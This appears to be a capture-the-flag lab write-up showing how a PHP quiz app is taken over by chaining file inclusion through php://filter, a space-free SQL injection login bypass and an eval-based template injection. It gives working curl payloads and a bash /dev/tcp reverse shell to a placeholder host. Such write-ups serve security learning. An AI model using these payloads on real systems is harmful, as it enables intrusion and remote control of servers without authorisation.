@@ -1,0 +1,479 @@
+cpt 
+**Target:** `176.16.46.128`
+**Lab:** cpt — web exploitation lab chaining Information Leakage → Broken Access Control → Code Injection (RCE)
+
+---
+
+## Table of Contents
+
+1. [Recon — Spotting the LFI](#1-recon--spotting-the-lfi)
+2. [Reading Source Code via PHP Filter Wrapper](#2-reading-source-code-via-php-filter-wrapper)
+3. [Enumerating Other PHP Files](#3-enumerating-other-php-files)
+4. [Reading `login.php` — Finding the SQLi](#4-reading-loginphp--finding-the-sqli)
+5. [Exploiting the SQL Injection (Auth Bypass)](#5-exploiting-the-sql-injection-auth-bypass)
+6. [Reading `admin.php` — Finding the Code Injection](#6-reading-adminphp--finding-the-code-injection)
+7. [Confirming RCE](#7-confirming-rce)
+8. [Getting a Reverse Shell](#8-getting-a-reverse-shell)
+9. [Post-Exploitation — Finding the Flag](#9-post-exploitation--finding-the-flag)
+10. [Troubleshooting Notes](#10-troubleshooting-notes)
+11. [Vulnerability Summary](#11-vulnerability-summary)
+
+---
+
+## 1. Recon — Spotting the LFI
+
+The app was first seen at:
+
+```
+176.16.46.128/?file=quiz.php
+```
+
+The `?file=` parameter is a classic sign of a PHP file inclusion pattern, usually something like:
+
+```php
+include($_GET['file']);
+```
+
+**Testing basic path traversal:**
+
+```bash
+176.16.46.128/?file=../../../../etc/passwd
+```
+
+**Output:**
+
+```
+HTTP ERROR 500
+176.16.46.128 is currently unable to handle this request.
+```
+
+→ Raw traversal doesn't work directly (the app likely appends `.php` or has some filtering), but this is still useful info — it confirms the parameter is being used in an `include`/`require` and triggers a fatal error on an unexpected path.
+
+---
+
+## 2. Reading Source Code via PHP Filter Wrapper
+
+Instead of trying to get code *executed*, we used the `php://filter` wrapper to get PHP source code returned as **base64**, which bypasses execution entirely:
+
+```
+176.16.46.128/?file=php://filter/convert.base64-encode/resource=quiz.php
+```
+
+**Output (truncated base64 blob):**
+
+```
+PD9waHAKCiRxdWl6emVzX2ZpbGUgPSAnZGF0YS9xdWl6emVzLmpzb24nOwokcmVzdWx0c19maWxlID0gJ2RhdGEvcmVzdWx0cy5qc29uJzsK...
+```
+
+**Decoding locally:**
+
+```bash
+echo "PD9waHAK...BASE64_BLOB..." | base64 -d > quiz.php
+cat quiz.php
+```
+
+**Key findings in `quiz.php`:**
+
+```php
+$user_id = $_COOKIE['user_id'] ?? null;   // trusted with ZERO validation
+$quiz_id = $_GET['quiz_id'] ?? null;
+$action = $_GET['action'] ?? 'list';
+
+$quizzes_file = 'data/quizzes.json';
+$results_file = 'data/results.json';
+```
+
+- The `user_id` cookie is trusted completely — no signature, no DB lookup. This is a **Broken Access Control** red flag.
+- Quiz data and results are stored in flat JSON files, not a SQL database (so no SQLi risk *here*).
+- No templating engine is used in this particular file.
+
+---
+
+## 3. Enumerating Other PHP Files
+
+Since `quiz.php` itself doesn't implement the `?file=` routing logic, another file must be doing the actual `include()`. We brute-forced likely filenames:
+
+```bash
+for f in router index config auth login header footer functions db template render app main; do
+  echo "=== $f ==="
+  curl -s "http://176.16.46.128/?file=php://filter/convert.base64-encode/resource=$f.php" | head -c 100
+  echo
+done
+```
+
+**Output:**
+
+```
+=== router ===
+
+=== index ===
+
+=== config ===
+
+=== auth ===
+
+=== login ===
+PD9waHAKc2Vzc2lvbl9zdGFydCgpOwoKdHJ5IHsKICAgICRkYiA9IG5ldyBTUUxpdGUzKCdkYXRhL2F1dGguZGInKTsKfSBjYXRj
+=== header ===
+
+=== footer ===
+
+=== functions ===
+
+=== db ===
+
+=== template ===
+
+=== render ===
+
+=== app ===
+
+=== main ===
+
+```
+
+→ Only **`login.php`** returned content. Every other candidate came back empty.
+
+---
+
+## 4. Reading `login.php` — Finding the SQLi
+
+```bash
+curl -s "http://176.16.46.128/?file=php://filter/convert.base64-encode/resource=login.php" | base64 -d > login.php
+cat login.php
+```
+
+**Full decoded source (relevant part):**
+
+```php
+<?php
+session_start();
+
+try {
+    $db = new SQLite3('data/auth.db');
+} catch (Exception $e) {
+    die("Database error.");
+}
+
+function messy_filter($input) {
+    return str_replace(' ', '', $input);
+}
+
+$error = '';
+
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $username = messy_filter($_POST['username'] ?? '');
+    $password = SQLite3::escapeString($_POST['password'] ?? '');
+    $query = "SELECT * FROM admins WHERE (username = '$username' AND password = '$password')";
+
+    $result = @$db->query($query);
+
+    if ($result) {
+        $row = $result->fetchArray(SQLITE3_ASSOC);
+        if ($row) {
+            $_SESSION['is_admin'] = true;
+            header('Location: /?file=admin.php');
+            exit;
+        } else {
+            $error = "Invalid credentials";
+        }
+    } else {
+        $error = "Database Error (Syntax?)";
+    }
+}
+```
+
+**The bug:**
+- `password` is properly escaped via `SQLite3::escapeString()`.
+- `username` only goes through `messy_filter()`, which **only strips spaces** — single quotes pass through untouched.
+- This means we can break out of the quoted string in the `username` field and inject arbitrary SQL logic, as long as the payload contains no spaces.
+
+---
+
+## 5. Exploiting the SQL Injection (Auth Bypass)
+
+**Payload (no spaces, to dodge `messy_filter`):**
+
+```
+x'OR'1'='1')--
+```
+
+**How it transforms the query:**
+
+```sql
+-- Original template:
+SELECT * FROM admins WHERE (username = '$username' AND password = '$password')
+
+-- After injection:
+SELECT * FROM admins WHERE (username = 'x'OR'1'='1')--' AND password = '...')
+```
+
+Breaking it down:
+- `username = 'x'` closes the string early
+- `OR '1'='1'` is always true
+- `)` closes the original parenthesis, keeping SQL syntactically valid
+- `--` is a SQLite comment, nullifying everything after it (including the password check)
+
+**Command:**
+
+```bash
+curl -i -c cookies.txt -b cookies.txt \
+  --data-urlencode "username=x'OR'1'='1')--" \
+  --data-urlencode "password=anything" \
+  "http://176.16.46.128/?file=login.php"
+```
+
+**Output:**
+
+```
+HTTP/1.1 302 Found
+Date: Sat, 19 Dec 2026 14:03:31 GMT
+Server: Apache/2.4.52 (Ubuntu)
+Set-Cookie: user_id=3d6dd538; expires=Sat, 19-Dec-2026 15:03:31 GMT; Max-Age=3600; path=/
+Set-Cookie: PHPSESSID=ng0dgc7qnau7ul35qo1hi13nnq; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Location: /?file=admin.php
+Content-Length: 0
+Content-Type: text/html; charset=UTF-8
+```
+
+→ `302 Found` redirecting to `admin.php` confirms the bypass worked. `$_SESSION['is_admin']` is now `true`, and the session cookie is saved in `cookies.txt` for reuse.
+
+---
+
+## 6. Reading `admin.php` — Finding the Code Injection
+
+With the authenticated session cookie, we read the admin panel's source the same way (note: `-b cookies.txt` is required here, since `admin.php` checks the session):
+
+```bash
+curl -s -b cookies.txt "http://176.16.46.128/?file=php://filter/convert.base64-encode/resource=admin.php" | base64 -d > admin.php
+cat admin.php
+```
+
+**The critical vulnerable block found inside `admin.php`:**
+
+```php
+if ($_POST['quiz_action'] === 'add_quiz') {
+
+    if (!class_exists('Smarty')) {
+        class SimpleSmarty {
+            public function fetch($template_string) {
+
+                if (strpos($template_string, 'string:') === 0) {
+                    $template_string = substr($template_string, 7);
+                }
+
+                $template = preg_replace_callback('/{php}(.*?){\/php}/s', function($matches) {
+                    ob_start();
+                    eval($matches[1]);          // <-- the actual vulnerability
+                    $output = ob_get_clean();
+                    return $output;
+                }, $template_string);
+                return $template;
+            }
+        }
+        $smarty = new SimpleSmarty();
+    }
+
+    $description = $_POST['quiz_description'] ?? '';
+    $compiled_description = $smarty->fetch('string:' . $description);
+
+    $new_quiz = [
+        'id' => bin2hex(random_bytes(8)),
+        'title' => $_POST['quiz_title'] ?? 'Untitled Quiz',
+        'description' => $compiled_description,
+        'passing_score' => $_POST['passing_score'] ?? 70,
+        'created_at' => date('Y-m-d H:i:s'),
+        'questions' => []
+    ];
+    $quizzes[] = $new_quiz;
+    file_put_contents($quizzes_file, json_encode($quizzes, JSON_PRETTY_PRINT));
+}
+```
+
+**The bug:** this fake "Smarty" template engine scans the user-supplied `quiz_description` for any text wrapped in `{php}...{/php}` and runs it through `eval()` — straight code execution, fully attacker-controlled, no sanitization at all.
+
+---
+
+## 7. Confirming RCE
+
+**Command (creating a quiz whose description runs `id`):**
+
+```bash
+curl -s -b cookies.txt \
+  --data-urlencode "quiz_action=add_quiz" \
+  --data-urlencode "quiz_title=Test" \
+  --data-urlencode "quiz_description={php}echo shell_exec('id');{/php}" \
+  --data-urlencode "passing_score=70" \
+  "http://176.16.46.128/?file=admin.php"
+```
+
+**Output (relevant part of the returned HTML / embedded JS quiz array):**
+
+```json
+{
+  "id": "ce7401630fb2dcdd",
+  "title": "Test",
+  "description": "uid=33(www-data) gid=33(www-data) groups=33(www-data)\n",
+  "passing_score": "70",
+  "created_at": "2026-12-19 14:09:22",
+  "questions": []
+}
+```
+
+**Verifying directly by reading the raw JSON file via LFI (bypasses any HTML-escaping in the UI):**
+
+```bash
+curl -s -b cookies.txt "http://176.16.46.128/?file=php://filter/convert.base64-encode/resource=data/quizzes.json" | base64 -d
+```
+
+**Output (relevant entry):**
+
+```json
+{
+    "id": "ce7401630fb2dcdd",
+    "title": "Test",
+    "description": "uid=33(www-data) gid=33(www-data) groups=33(www-data)\n",
+    "passing_score": "70",
+    "created_at": "2026-12-19 14:09:22",
+    "questions": []
+}
+```
+
+→ **RCE confirmed as `www-data`.**
+
+---
+
+## 8. Getting a Reverse Shell
+
+**Step 1 — start a listener on the attacking machine (Kali):**
+
+```bash
+nc -lvnp 4444
+```
+
+**Step 2 — trigger the reverse shell through the same injection point:**
+
+```bash
+curl -s -b cookies.txt \
+  --data-urlencode "quiz_action=add_quiz" \
+  --data-urlencode "quiz_title=Shell" \
+  --data-urlencode "quiz_description={php}exec(\"/bin/bash -c 'bash -i >& /dev/tcp/YOUR_IP/4444 0>&1'\");{/php}" \
+  --data-urlencode "passing_score=70" \
+  "http://176.16.46.128/?file=admin.php"
+```
+
+> **Note:** this request hangs/blocks because the spawned `bash -i` never exits on its own — the PHP worker handling the request stays busy. This can also tie up an Apache worker slot if the pool is small (see [Troubleshooting Notes](#10-troubleshooting-notes)).
+
+**Output on the `nc` listener:**
+
+```
+Listening on 0.0.0.0 4444
+Connection received on 176.16.46.128 32952
+bash: cannot set terminal process group (500): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@ip-176-16-46-128:/var/www/html$
+```
+
+**Shell stabilization:**
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# then Ctrl+Z
+stty raw -echo; fg
+# press Enter twice
+export TERM=xterm
+```
+
+---
+
+## 9. Post-Exploitation — Finding the Flag
+
+```bash
+www-data@ip-176-16-46-128:/var/www/html$ cd ..
+www-data@ip-176-16-46-128:/var/www$ ls
+```
+```
+html
+```
+
+```bash
+www-data@ip-176-16-46-128:/var/www$ cd ..
+www-data@ip-176-16-46-128:/var$ ls
+```
+```
+backups  crash  local  log   opt    snap   tmp
+cache    lib    lock   mail  run    spool  www
+```
+
+```bash
+www-data@ip-176-16-46-128:/var$ cd ..
+www-data@ip-176-16-46-128:/$ ls
+```
+```
+bin   dev  home   lib32  libx32     media  opt   root  sbin  srv  tmp  var
+boot  etc  lib    lib64  lost+found mnt    proc  run   snap  sys  usr
+```
+
+```bash
+www-data@ip-176-16-46-128:/$ cd home
+www-data@ip-176-16-46-128:/home$ ls
+```
+```
+local.txt  ubuntu
+```
+
+```bash
+www-data@ip-176-16-46-128:/home$ cat local.txt
+```
+```
+flag_b4d9c61b_6552_4259_bbaf_32fb975d2f15
+```
+
+→ **Flag found and submitted.** Score: 80/80, 1/1 flags captured.
+
+---
+
+## 10. Troubleshooting Notes
+
+While repeating the exploit for a second quiz (`Test2`), a `curl` request to `login.php` appeared to **hang indefinitely** (had to be killed with `Ctrl+C`):
+
+```bash
+curl -i -c cookies.txt -b cookies.txt \
+  --data-urlencode "username=x'OR'1'='1')--" \
+  --data-urlencode "password=anything" \
+  "http://176.16.46.128/?file=login.php"
+^C
+```
+
+**Root cause:** an earlier reverse-shell payload was sent **without backgrounding it** (`exec("bash -i >& /dev/tcp/...")`, no trailing `&`). The spawned interactive `bash` process never exits, so the PHP/Apache worker that handled that request stays occupied forever. With a limited worker pool, this can make *other* requests queue up and appear to hang.
+
+**Fix — always background long-running payloads so the PHP request returns immediately:**
+
+```bash
+{php}exec("nohup bash -c 'bash -i >& /dev/tcp/YOUR_IP/4444 0>&1' > /dev/null 2>&1 &");{/php}
+```
+
+**General checklist when a request unexpectedly hangs:**
+1. Check other terminal tabs/sessions for a still-running reverse shell payload that was sent without `&`.
+2. Add `--max-time 10` to `curl` calls during testing to avoid indefinite hangs.
+3. Verify the session cookie is still valid — if `admin.php` redirects to `login.php` (`302` + `Location: /?file=login.php`), the session expired and `exit;` right after the `header()` call means `curl -s` returns completely empty output (no visible error).
+4. Re-authenticate via the SQLi payload to refresh `cookies.txt` if needed.
+
+---
+
+## 11. Vulnerability Summary
+
+| # | Vulnerability | Location | Impact |
+|---|---|---|---|
+| 1 | **Local File Inclusion (LFI) / Information Leakage** | `?file=` parameter | Read arbitrary PHP source via `php://filter/convert.base64-encode` |
+| 2 | **Broken Access Control (SQL Injection)** | `login.php` — `username` field | `messy_filter()` only strips spaces, not quotes → full authentication bypass |
+| 3 | **Code Injection → RCE** | `admin.php` — fake Smarty `fetch()` | `{php}...{/php}` content passed straight to `eval()` → arbitrary PHP/command execution as `www-data` |
+
+**Chain:** LFI (read source, understand the app) → SQLi (bypass auth, reach admin panel) → Template/`eval()` injection (achieve RCE) → reverse shell → flag.
+
+---
+
+*Lab: cpt
